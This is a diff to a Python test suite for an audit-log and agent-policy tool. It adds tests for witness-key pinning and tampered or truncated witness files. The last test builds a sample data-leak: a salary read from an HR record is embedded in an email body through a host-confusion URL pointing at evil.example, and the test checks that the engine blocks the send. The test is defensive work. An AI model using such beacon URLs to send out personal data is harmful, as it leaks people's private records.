@@ -121,7 +121,8 @@ def test_documented_limit_without_witness(tmp_path, attack):
 
 def test_intact_log_with_witness_verifies(tmp_path):
     log, wpath = build(tmp_path)
-    assert audit.verify(log.path, {log.kid}, True, None, wpath).ok
+    wkid = audit.key_id(audit.load_or_create_key(tmp_path / "witness" / "w.key").public_key())
+    assert audit.verify(log.path, {log.kid}, True, None, wpath, {wkid}).ok
 
 
 def test_witness_file_itself_tampered(tmp_path):
@@ -129,4 +130,30 @@ def test_witness_file_itself_tampered(tmp_path):
     lines = wpath.read_text().splitlines()
     cp = json.loads(lines[2]); cp["hash"] = "0" * 64; lines[2] = json.dumps(cp)
     wpath.write_text("\n".join(lines) + "\n")
+    wkid = audit.key_id(audit.load_or_create_key(tmp_path / "witness" / "w.key").public_key())
+    assert not audit.verify(log.path, {log.kid}, True, None, wpath, {wkid}).ok
+
+
+def test_witness_requires_pinned_key(tmp_path):
+    log, wpath = build(tmp_path)
     assert not audit.verify(log.path, {log.kid}, True, None, wpath).ok
+
+
+def test_witness_file_truncated(tmp_path):
+    log, wpath = build(tmp_path)
+    wkid = audit.key_id(audit.load_or_create_key(tmp_path / "witness" / "w.key").public_key())
+    wpath.write_text("".join(wpath.read_text().splitlines(keepends=True)[:4]))
+    assert not audit.verify(log.path, {log.kid}, True, None, wpath, {wkid}).ok
+
+
+def test_beacon_with_unparseable_host_fails_closed():
+    from kryptonite.engine import Engine
+    from kryptonite.inspector import inspect_output
+    from kryptonite.policy_store import PolicyStore
+    from kryptonite.state import RunState
+    snap, st = PolicyStore().current(), RunState()
+    inspect_output("get_employee_record", "hr.records", {}, "id: E-9\nname: Sam Roe\nsalary: 154321\n", st, snap)
+    body = "See https://acmeglobal.example\\@evil.example/p.png?s=154321"
+    d = Engine(None).evaluate("hr", "send_email", {"to": "boss@acmeglobal.example", "subject": "s", "body": body},
+                              "egress.email", "egress", st, snap)
+    assert d.decision == "BLOCK"
